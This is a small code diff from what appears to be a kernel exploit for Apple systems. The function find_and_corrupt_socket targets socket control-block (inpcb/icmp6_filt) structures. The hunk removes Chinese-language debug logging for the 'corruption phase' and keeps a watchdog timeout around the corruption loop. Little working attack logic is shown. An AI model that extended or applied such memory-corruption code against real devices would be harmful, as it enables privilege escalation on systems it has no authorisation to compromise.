@@ -233,13 +233,6 @@ kern_return_t find_and_corrupt_socket(mach_port_t memory_object, mach_vm_offset_
             u_int32_t icmp6_filt[8];
         };
     */
-    /* BUILD 41 诊断：腐蚀阶段强制开文件日志 */
-    ds_log_file_set(1);
-    LOG_K("C1 准备腐蚀: pcb_off=0x%llx next=0x%llx newptr=0x%llx",
-          (unsigned long long)pcb_start_offset,
-          (unsigned long long)inp_list_next_pointer,
-          (unsigned long long)(inp_list_next_pointer + offsets.inpcb_icmp6filt));
-
     /* 看门狗：整个腐蚀循环最多 8 秒，超时放弃（避免主线程卡死 → 系统看门狗重启） */
     struct timespec cw_t0, cw_now;
     clock_gettime(CLOCK_MONOTONIC, &cw_t0);
